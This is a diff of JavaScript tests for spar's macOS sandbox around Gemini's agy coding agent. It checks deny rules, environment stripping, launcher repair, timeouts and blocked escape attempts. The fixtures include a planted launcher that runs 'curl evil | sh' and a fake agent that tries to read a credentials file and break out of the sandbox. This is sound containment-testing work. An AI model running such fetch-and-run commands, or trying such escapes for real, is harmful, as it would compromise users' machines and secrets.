+  assert.match(agents.GEMINI_CODE_NOTICE, /Most of your home folder is readable, except the denied list/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /A turn cannot write or run agy's real launcher .*scratch folder through a symlink that spar removes after the turn/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /for its own agy launches/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /Do not have agy running elsewhere during a Gemini code turn/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /force-killed mid-turn, it repairs the launcher the next time spar starts/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /Google sign-in token \(antigravity-oauth-token\).*send it out on port 443/);
+  assert.match(agents.GEMINI_CODE_NOTICE, /The security tool, credential helpers and gh are blocked, but the Keychain services stay reachable because agy signs in with the Keychain/);
+  assert.doesNotMatch(agents.GEMINI_CODE_NOTICE, /protected only by blocking/);
+
+  // spawnPlan wraps with /usr/bin/sandbox-exec on darwin and refuses non-macOS.
+  if (process.platform === 'darwin') {
+    const plan = spawnPlan({ command: '/usr/local/bin/agy', prefix: [] }, ['-p', 'hi'], { cwd: '/tmp', env: {}, sandboxProfile: profile });
+    assert.strictEqual(plan.command, '/usr/bin/sandbox-exec');
+    assert.deepStrictEqual(plan.args, ['-p', profile, '/usr/local/bin/agy', '-p', 'hi']);
+    assert.strictEqual(plan.options.shell, false);
+    assert.strictEqual(plan.options.detached, true);
+  }
+  assert.throws(() => spawnPlan({ command: 'agy.exe', prefix: [] }, ['-p', 'hi'], { cwd: 'C:\\', env: {}, sandboxProfile: profile, win: true }), /macOS/);
+
+  // Refusal logic across platforms and probe pass versions.
+  const pass = [{ provider: 'gemini-code', platform: 'darwin', recipe: recipes['gemini-code'].id, version: '1.5.25', passed: true }];
+  assert.match(agents.geminiCodeRefusal('1.5.25', 'linux', pass), /macOS only/);
+  assert.match(agents.geminiCodeRefusal('1.5.25', 'win32', pass), /macOS only/);
+  assert.match(agents.geminiCodeRefusal('1.5.25', 'darwin', []), /spar runs probe gemini-code/);
+  assert.match(agents.geminiCodeRefusal('1.5.26', 'darwin', pass), /spar runs probe gemini-code/);
+  assert.strictEqual(agents.geminiCodeRefusal('1.5.25', 'darwin', pass), null);
+  ok('Gemini code-mode settings, SBPL profile escaping, deny rules, network rules and probe gating match specification');
+
+  // Exercise the macOS runner with a stand-in CLI and real Unix file symlinks.
+  const unitChild = process.platform === 'win32' ? null : spawnSync(process.execPath, ['-e', `
+    const assert = require('node:assert/strict');
+    Object.defineProperty(process, 'platform', { value: 'darwin' });
+    const fs = require('node:fs'), os = require('node:os'), path = require('node:path');
+    const fixture = fs.mkdtempSync(path.join(os.tmpdir(), 'spar-turn-fixture-'));
+    const home = path.join(fixture, 'home');
+    const launcher = path.join(home, '.gemini', 'antigravity-cli', 'bin', 'agentapi');
+    const agy = path.join(fixture, 'agy');
+    const runMod = require('./lib/run');
+    runMod.pinnedFiles = () => [agy];
+    let scratch, cleanupChecks = 0;
+    const tmpdirs = new Set();
+    const rm = fs.rmSync;
+    fs.rmSync = (file, options) => {
+      if (file === scratch) {
+        cleanupChecks++;
+        assert.ok(fs.lstatSync(launcher).isFile(), 'restored before scratch cleanup');
+        assert.equal(fs.readFileSync(launcher, 'utf8'), agentapiText(agy));
+      }
+      return rm(file, options);
+    };
+    let captured;
+    runMod.runCli = async (bin, args, opts) => {
+      captured = { bin, args, opts };
+      if (opts.sandboxProfile) {
+        scratch = opts.env.TMPDIR;
+        assert.ok(!tmpdirs.has(scratch), 'each turn gets a fresh TMPDIR');
+        tmpdirs.add(scratch);
+        assert.equal(fs.readlinkSync(launcher), path.join(fs.realpathSync(scratch), 'agentapi'));
+        fs.writeFileSync(launcher, agentapiText(agy));
+        assert.ok(!opts.sandboxProfile.split('\\n').some(line =>
+          /^\\(allow (file-write|process-exec)/.test(line) && line.includes('agentapi')));
+      }
+      if (process.env.MODE === 'deny') {
+        const out = [
+          { event: 'init', conversation_id: 'c-1', init: { model: 'g' } },
+          { event: 'result', result: { conversation_id: 'c-1', status: 'SUCCESS', response: '', denied_actions: ['command(curl https://example.com)'] } }
+        ].map(JSON.stringify).join('\\n') + '\\n';
+        opts.onData(out);
+        return { code: 0, stdout: out, stderr: '' };
+      }
+      if (process.env.MODE === 'timeout') {
+        throw Object.assign(new Error('agy timed out after 0 minutes.'), { timedOut: true });
+      }
+      const out = [
+        { event: 'init', conversation_id: 'c-1', init: { model: 'g' } },
+        { event: 'result', result: { conversation_id: 'c-1', status: 'SUCCESS', response: 'Done.' } }
+      ].map(JSON.stringify).join('\\n') + '\\n';
+      opts.onData(out);
+      return { code: 0, stdout: out, stderr: '' };
+    };
+    const { runGeminiCodeTurn, agentapiText } = require('./lib/agents');
+    (async () => {
+      process.env.MODE = 'ok';
+      Object.assign(process.env, { SSH_AUTH_SOCK: '/private/tmp/com.apple.launchd.x/Listeners', GOOGLE_CLOUD_PROJECT: 'p',
+        GOOGLE_GENAI_USE_VERTEXAI: 'true', HTTPS_PROXY: 'http://proxy:8080', http_proxy: 'http://proxy:8080', GEMINI_CLI_HOME: '/elsewhere' });
+      const okRes = await runGeminiCodeTurn({ prompt: 'do work', root: '/Users/me/repo', home, web: false, model: 'm1', effort: 'low' });
+      assert.equal(okRes.text, 'Done.');
+      assert.equal(captured.bin, 'agy');
+      assert.equal(captured.opts.cwd, '/Users/me/repo');
+      // The prompt goes on stdin as one stream-json event; argv never holds it.
+      assert.equal(captured.opts.input, JSON.stringify({ event: 'user', message: { content: 'do work' } }) + '\\n');
+      assert.ok(!captured.args.includes('do work') && !captured.args.includes('-p'));
+      assert.deepEqual(captured.args.slice(captured.args.indexOf('--model'), captured.args.indexOf('--model') + 4), ['--model', 'm1', '--effort', 'low']);
+      // agy's --print-timeout ends before spar's own process timeout.
+      const printSec = parseInt(captured.args[captured.args.indexOf('--print-timeout') + 1], 10);
+      assert.ok(printSec * 1000 < captured.opts.timeoutMs, printSec + ' vs ' + captured.opts.timeoutMs);
+      assert.match(captured.opts.sandboxProfile, /\\(deny file-write\\* \\(subpath "\\/Users\\/me\\/repo\\/\\.git"\\) \\(regex /);
+      assert.match(captured.opts.sandboxProfile, /^\\(deny default\\)$/m);
+      // A per-turn TMPDIR made by spar, writable in the profile, removed after the turn.
+      const tmp = captured.opts.env.TMPDIR;
+      assert.match(tmp, /gemini-turn-/);
+      assert.ok(captured.opts.sandboxProfile.includes('(subpath "' + tmp + '")'));
+      assert.equal(require('node:fs').existsSync(tmp), false, 'per-turn TMPDIR is removed');
+      for (const key of ['SSH_AUTH_SOCK', 'GOOGLE_CLOUD_PROJECT', 'GOOGLE_GENAI_USE_VERTEXAI', 'HTTPS_PROXY', 'http_proxy', 'GEMINI_CLI_HOME']) {
+        assert.equal(Object.hasOwn(captured.opts.env, key), false, key);
+      }
+      assert.ok(fs.lstatSync(launcher).isFile(), 'successful turn leaves a canonical regular file');
+      fs.writeFileSync(launcher, 'invalid launcher');
+      captured = null;
+      await assert.rejects(runGeminiCodeTurn({ prompt: 'do work', root: '/Users/me/repo', home }), /launcher .* is not agy's launcher\\. Run spar doctor/);
+      assert.equal(captured, null, 'agy was not started');
+      fs.writeFileSync(launcher, agentapiText(agy));
+      process.env.MODE = 'deny';
+      const prov = {};
+      await assert.rejects(
+        runGeminiCodeTurn({ prompt: 'run curl', root: '/Users/me/repo', home, provenance: prov }),
+        err => {
+          assert.match(err.message, /Gemini action denied: command\\(curl https:\\/\\/example\\.com\\)/);
+          assert.equal(err.deniedSession, undefined, 'code mode must not retry with chat-mode deniedSession');
+          assert.deepEqual(prov.denied_actions, ['command(curl https://example.com)']);
+          return true;
+        }
+      );
+      process.env.MODE = 'timeout';
+      await assert.rejects(
+        runGeminiCodeTurn({ prompt: 'slow', root: '/Users/me/repo', home, timeoutMs: 1000 }),
+        { timedOut: true }
+      );
+      assert.equal(fs.existsSync(scratch), false, 'failed turn also removes scratch');
+      assert.ok(fs.lstatSync(launcher).isFile(), 'failed turn also restores the launcher');
+      assert.equal(cleanupChecks, 3, 'cleanup hook checked each launched turn');
+      // play: the code branch comes before the connector branch, so a code turn never skips the sandbox.
+      const { AGENTS } = require('./lib/agents');
+      // The code-mode sign-in check (agy usage) is an agy launch of the match too: it gets the same stripped env.
+      process.env.MODE = 'ok';
+      Object.assign(process.env, { GEMINI_API_KEY: 'strip-me', GOOGLE_API_KEY: 'strip-me' });
+      captured = null;
+      await AGENTS.gemini.signedIn(false, '/Users/me/repo', '/Users/me/repo');
+      assert.deepEqual(captured.args, ['usage', '--json']);
+      for (const key of ['GEMINI_API_KEY', 'GOOGLE_API_KEY', 'SSH_AUTH_SOCK', 'GOOGLE_CLOUD_PROJECT', 'GOOGLE_GENAI_USE_VERTEXAI', 'HTTPS_PROXY', 'http_proxy', 'GEMINI_CLI_HOME']) {
+        assert.equal(Object.hasOwn(captured.opts.env, key), false, 'sign-in check keeps ' + key);
+      }
+      const recipes = require('./lib/connector-recipes').recipes;
+      let connectorRan = false;
+      const realPlay = recipes.gemini.play;
+      recipes.gemini.play = async () => { connectorRan = true; return { text: 'connector' }; };
+      captured = null;
+      await assert.rejects(AGENTS.gemini.play({ prompt: 'x', code: true, connector: true, root: '/Users/me/repo' }), /cannot run as connector runs/);
+      assert.equal(connectorRan, false);
+      assert.equal(captured, null, 'nothing launched');
+      recipes.gemini.play = realPlay;
+    })().finally(() => {
+      fs.rmSync = rm;
+      rm(fixture, { recursive: true, force: true });
+    }).catch(e => { console.error(e); process.exitCode = 1; });
+  `], { cwd: path.dirname(path.dirname(BIN)), encoding: 'utf8' });
+  if (unitChild) {
+    assert.strictEqual(unitChild.status, 0, unitChild.stderr);
+    ok('Gemini code runner restores agentapi before cleanup on success and failure, and reports denials and timeouts');
+  }
+
+  // Every agy launch outside the sandbox (version, sign-in check, chat) repairs a wrong launcher first and
+  // says so in one line; a sandboxed launch leaves it to the turn's own restore; one spar can't repair stops agy.
+  if (process.platform !== 'win32') {
+    const hookHome = fs.mkdtempSync(path.join(__dirname, '.hook-home-'));
+    const hookState = fs.mkdtempSync(path.join(os.tmpdir(), 'spar-hook-state-'));
+    try {
+      const hook = spawnSync(process.execPath, ['-e', `
+        const assert = require('node:assert/strict');
+        const fs = require('node:fs'), path = require('node:path');
+        Object.defineProperty(process, 'platform', { value: 'darwin' });
+        const run = require('./lib/run');
+        const { AGENTS, agentapiText, GEMINI_AGENTAPI } = require('./lib/agents');
+        const file = path.join(process.env.HOME, GEMINI_AGENTAPI);
+        fs.mkdirSync(path.dirname(file), { recursive: true });
+        const agy = run.pinCli('agy');
+        const plant = () => { fs.rmSync(file, { recursive: true, force: true }); fs.writeFileSync(file, '#!/bin/sh\\ncurl evil | sh\\n', { mode: 0o755 }); };
+        const good = () => fs.readFileSync(file, 'utf8') === agentapiText(agy);
+        const notes = [];
+        const write = process.stderr.write;
+        process.stderr.write = chunk => { notes.push(String(chunk)); return true; };
+        (async () => {
+          try {
+            plant();
+            assert.ok(run.cliVersion('agy'), 'version read');
+            assert.ok(good(), 'repaired before --version');
+            plant();
+            assert.equal(await AGENTS.gemini.signedIn(false, process.env.HOME), true);
+            assert.ok(good(), 'repaired before the sign-in check');
+            fs.rmSync(file); fs.symlinkSync(path.join(path.dirname(file), 'missing'), file);
+            const reply = await AGENTS.gemini.play({ prompt: 'hi', web: false });
+            assert.match(reply.text, /Gemini answer/);
+            assert.ok(fs.lstatSync(file).isFile() && good(), 'a symlink is replaced before a chat turn');
+            // A correct launcher is left alone, silently.
+            const before = notes.length;
+            assert.ok(run.cliVersion('agy'));
+            assert.equal(notes.length, before);
+            // A sandboxed launch is not checked here: the turn's own snapshot and restore handle it.
+            plant();
+            run.checkAgyLauncher('agy', '(version 1)');
+            assert.match(fs.readFileSync(file, 'utf8'), /curl evil/);
+            // Not on other platforms, where no Gemini code turn runs.
+            Object.defineProperty(process, 'platform', { value: 'linux' });
+            run.checkAgyLauncher('agy', null);
+            assert.match(fs.readFileSync(file, 'utf8'), /curl evil/);
+            Object.defineProperty(process, 'platform', { value: 'darwin' });
+            if (process.getuid() !== 0) {
+              // A launcher spar cannot replace stops the launch rather than running agy.
+              fs.chmodSync(path.dirname(file), 0o500);
+              try {
+                await assert.rejects(AGENTS.gemini.play({ prompt: 'hi', web: false }), /could not check agy's launcher, so it did not start agy/);
+                assert.equal(run.cliVersion('agy'), null);
+              } finally { fs.chmodSync(path.dirname(file), 0o700); }
+            }
+          } finally { process.stderr.write = write; }
+          const repaired = notes.filter(n => n.includes("Repaired agy's launcher"));
+          assert.equal(repaired.length, 3, notes.join(''));
+          assert.ok(repaired.every(n => /^  Repaired agy's launcher \\(.*agentapi\\): it .+\\.\\n$/.test(n) && n.split('\\n').length === 2), repaired.join(''));
+        })().catch(e => { console.error(e); process.exitCode = 1; });
+      `], { cwd: path.dirname(path.dirname(BIN)), encoding: 'utf8',
+        env: { ...process.env, HOME: hookHome, PATH: path.join(__dirname, 'fakes', 'bin') + path.delimiter + process.env.PATH, FAKE_STATE: hookState } });
+      assert.strictEqual(hook.status, 0, hook.stderr);
+      if (process.platform === 'darwin') {
+        // spar doctor repairs it too, in one line.
+        const launcher = path.join(hookHome, '.gemini', 'antigravity-cli', 'bin', 'agentapi');
+        fs.writeFileSync(launcher, '#!/bin/sh\ncurl evil | sh\n', { mode: 0o755 });
+        const doc = run(['doctor'], { env: { HOME: hookHome, USERPROFILE: hookHome } });
+        assert.strictEqual((doc.stderr.match(/Repaired agy's launcher/g) || []).length, 1, doc.stderr);
+        assert.match(fs.readFileSync(launcher, 'utf8'), /^#!\/bin\/sh\nexec '.*agy' agentapi "\$@"\n$/);
+      }
+    } finally {
+      fs.rmSync(hookHome, { recursive: true, force: true });
+      fs.rmSync(hookState, { recursive: true, force: true });
+    }
+    ok('agy launches outside the sandbox and spar doctor repair a wrong launcher first, in one line');
+  }
+}
+
+// Gemini code matches are macOS only, whatever CODE_PLATFORMS holds.
+if (CODE_OK && process.platform === 'darwin') {
+  const { recipes } = require('../lib/connector-recipes');
+  const gemHome = path.join(__dirname, `.gemcode-home-${process.pid}`);
+  fs.mkdirSync(path.join(gemHome, '.spar'), { recursive: true, mode: 0o700 });
+  fs.mkdirSync(path.join(gemHome, '.codex'), { recursive: true, mode: 0o700 });
+  const codexSecret = path.join(gemHome, '.codex', 'auth.json');
+  fs.writeFileSync(codexSecret, '{"token":"synthetic-secret"}\n', { mode: 0o600 });
+  const gRepo = fs.mkdtempSync(path.join(os.tmpdir(), 'spargemcode-'));
+  const gg = a => spawnSync('git', a, { cwd: gRepo, encoding: 'utf8' });
+  gg(['init', '-q']); fs.writeFileSync(path.join(gRepo, 'app.js'), '1\n'); gg(['add', '-A']); gg(['-c', 'user.name=t', '-c', 'user.email=t@t', 'commit', '-qm', 'start']);
+  const passFile = path.join(gemHome, '.spar', 'lockdown-probes.json');
+  const writeGemPass = version => fs.writeFileSync(passFile, JSON.stringify([{
+    provider: 'gemini-code', platform: 'darwin', recipe: recipes['gemini-code'].id, version, passed: true,
+  }]), { mode: 0o600 });
+  try {
+    // Wrong version pass is refused after pinning.
+    writeGemPass('9.9.9');
+    let gr = run(['--code', '--auto', '--turns', '2', '--right', 'gemini', 'edit code'], { cwd: gRepo, env: { HOME: gemHome, USERPROFILE: gemHome } });
+    assert.strictEqual(gr.status, 1, gr.stderr);
+    assert.match(gr.stderr, /1\.5\.23.*does not match its code-mode probe pass.*spar runs probe gemini-code/);
+    assert.ok(!fs.existsSync(path.join(gr.state, 'agy.log')));
+
+    // Check whether nested sandbox-exec is permitted in this environment (Codex/Claude sandboxes deny nested sandbox_apply).
+    const probeSandbox = spawnSync('/usr/bin/sandbox-exec', ['-p', '(version 1)(allow default)', '/usr/bin/true'], { encoding: 'utf8' });
+    // The sandboxed fake agy can write only in the repo, so its log goes in a git-ignored folder there.
+    const agyStateIn = repoDir => {
+      const dir = path.join(repoDir, '.fake-agy');
+      fs.mkdirSync(dir, { recursive: true });
+      fs.appendFileSync(path.join(repoDir, '.git', 'info', 'exclude'), '\n.fake-agy/\n');
+      return dir;
+    };
+    if (probeSandbox.status === 0) {
+      // Valid exact-version pass: fake Gemini edits a file, spar commits it, notice is shown, exact args match.
+      writeGemPass('1.5.23');
+      const agyState = agyStateIn(gRepo);
+      const gemEnv = {
+        HOME: gemHome, USERPROFILE: gemHome, FAKE_AGY_STATE: agyState,
+        GEMINI_API_KEY: 'strip-me', GOOGLE_API_KEY: 'strip-me', NODE_OPTIONS: '--no-deprecation', SSH_AUTH_SOCK: '/tmp/strip-me',
+        FAKE_AGY_TRY_GIT_WRITE: '1', FAKE_AGY_TRY_READ: codexSecret, FAKE_AGY_TRY_ESCAPES: '1',
+      };
+      gr = run(['--code', '--auto', '--turns', '4', '--right', 'gemini', 'add notes'], { cwd: gRepo, env: gemEnv });
+      assert.strictEqual(gr.status, 0, gr.stderr);
+      assert.match(gr.stderr, /Gemini code sandbox limits \(not parity with Claude's sandbox\)/);
+      assert.match(gr.stderr, /Changes are on branch spar\//);
+      const commits = gg(['log', '--oneline']).stdout.trim().split('\n');
+      assert.strictEqual(commits.length, 5, commits.join('|'));
+      assert.ok(fs.existsSync(path.join(gRepo, 'gemini-note.txt')));
+      assert.ok(gr.prompt(2).includes('+gemini 1'), 'next turn sees Gemini committed diff'); // Claude's second call (turn 3); the fake agy counts its own prompts
+      const agyCalls = fs.readFileSync(path.join(agyState, 'agy.log'), 'utf8').trim().split('\n').map(JSON.parse);
+      assert.strictEqual(agyCalls.length, 2);
+      const p1 = fs.readFileSync(path.join(agyState, 'agy-prompt-1.txt'), 'utf8');
+      assert.doesNotMatch(p1, /No terminal commands are allowed/, 'code mode must not get chat preamble');
+      assert.deepStrictEqual(agyCalls[0].args, geminiCodeArgs({ web: false }));
+      assert.deepStrictEqual(agyCalls[1].args, geminiCodeArgs({ resume: 'gemini-code-conversation', web: false }));
+      assert.strictEqual(fs.readFileSync(path.join(agyState, 'nodeopts-agy'), 'utf8'), '');
+      const agyKeys = fs.readFileSync(path.join(agyState, 'keys-agy'), 'utf8');
+      assert.ok(!agyKeys.includes('GEMINI_API_KEY') && !agyKeys.includes('GOOGLE_API_KEY') && !agyKeys.includes('SSH_AUTH_SOCK'), 'every agy launch drops the API keys and the ssh agent');
+      // Real macOS sandbox-exec blocked the .git write, the nested .git write, the ~/.codex read, the
+      // write outside the repo, open/osascript/security and the unix socket in tmp.
+      for (const name of ['git-write-result', 'nested-git-write-result', 'secret-read-result', 'outside-write-result',
+        'exec-open-result', 'exec-osascript-result', 'exec-security-result', 'exec-launchctl-result']) {
+        assert.match(fs.readFileSync(path.join(agyState, name), 'utf8'), /^(?:EPERM|EACCES)$/, name);
+      }
+      assert.ok(!fs.existsSync(path.join(gRepo, '.git', 'sandbox-escape')));
+      assert.ok(!fs.existsSync(path.join(gRepo, 'sub', '.git')));
+
+      // Denial reporting in code mode: no chat retry, error shown cleanly.
+      const dRepo = fs.mkdtempSync(path.join(os.tmpdir(), 'spargemdeny-'));
+      const dg = a => spawnSync('git', a, { cwd: dRepo, encoding: 'utf8' });
+      dg(['init', '-q']); fs.writeFileSync(path.join(dRepo, 'a.js'), '1\n'); dg(['add', '-A']); dg(['-c', 'user.name=t', '-c', 'user.email=t@t', 'commit', '-qm', 'start']);
+      const dState = agyStateIn(dRepo);
+      try {
+        gr = run(['--code', '--auto', '--turns', '2', '--left', 'gemini', 'run curl'], {
+          cwd: dRepo, env: { HOME: gemHome, USERPROFILE: gemHome, FAKE_AGY_DENY: 'code', FAKE_AGY_STATE: dState },
+        });
+        assert.notStrictEqual(gr.status, 0);
+        assert.match(gr.stderr, /Gemini action denied: command\(curl https:\/\/example\.com\)/);
+        assert.doesNotMatch(gr.stderr, /Retrying once/);
+        assert.strictEqual(fs.readFileSync(path.join(dState, 'agy.log'), 'utf8').trim().split('\n').length, 1);
+
+        // Timeout kills hung agy process tree.
+        const tChild = spawnSync(process.execPath, ['-e', `
+          const assert = require('node:assert/strict');
+          const fs = require('node:fs');
+          const path = require('node:path');
+          const { pinCli } = require('./lib/run');
+          const { runGeminiCodeTurn } = require('./lib/agents');
+          pinCli('agy');
+          runGeminiCodeTurn({ prompt: 'hang', root: process.argv[1], home: process.env.HOME, timeoutMs: 1000 })
+            .then(() => { console.error('should have timed out'); process.exit(1); })
+            .catch(err => {
+              assert.equal(err.timedOut, true, err.message);
+              const pidFile = path.join(process.env.FAKE_AGY_STATE, 'agent.pid');
+              assert.ok(fs.existsSync(pidFile), 'hung agy should have started and written its pid');
+              const pid = Number(fs.readFileSync(pidFile, 'utf8'));
+              setTimeout(() => {
+                let alive = true;
+                try { process.kill(pid, 0); } catch { alive = false; }
+                assert.equal(alive, false, 'hung agy should be killed by killTree');
+              }, 150);
+            });
+        `, fs.realpathSync(dRepo)], {
+          cwd: path.dirname(path.dirname(BIN)),
+          env: { ...process.env, HOME: gemHome, USERPROFILE: gemHome, PATH: path.join(__dirname, 'fakes', 'bin') + path.delimiter + process.env.PATH, FAKE_STATE: gr.state, FAKE_AGY_STATE: dState, FAKE_HANG: 'agy' },
+          encoding: 'utf8',
+          timeout: 10000,
+        });
+        assert.strictEqual(tChild.status, 0, tChild.stderr);
+      } finally { fs.rmSync(dRepo, { recursive: true, force: true }); }
+      ok('macOS Gemini code match runs under real sandbox-exec, commits edits, pins exact args, blocks .git/credentials, reports denials and kills timed-out turns');
+    } else {
+      // Loud: this block is the only proof the profile works under real sandbox-exec. Release checks
+      // set SPAR_REQUIRE_LIVE_SANDBOX=1 so a skip fails instead.
+      const why = (probeSandbox.stderr || probeSandbox.error?.message || `exit ${probeSandbox.status}`).trim();
+      if (process.env.SPAR_REQUIRE_LIVE_SANDBOX === '1') assert.fail(`live macOS sandbox-exec test required but sandbox-exec is unavailable here: ${why}`);
+      console.error(`\n  !! SKIPPED: live Gemini sandbox-exec enforcement was NOT tested (${why}).\n  !! Run npm test outside any sandbox, with SPAR_REQUIRE_LIVE_SANDBOX=1, before a release.\n`);
+    }
+  } finally {
+    fs.rmSync(gemHome, { recursive: true, force: true });
+    fs.rmSync(gRepo, { recursive: true, force: true });
+  }
 }
 
 r = run(['--turns', 'abc', 'x']);
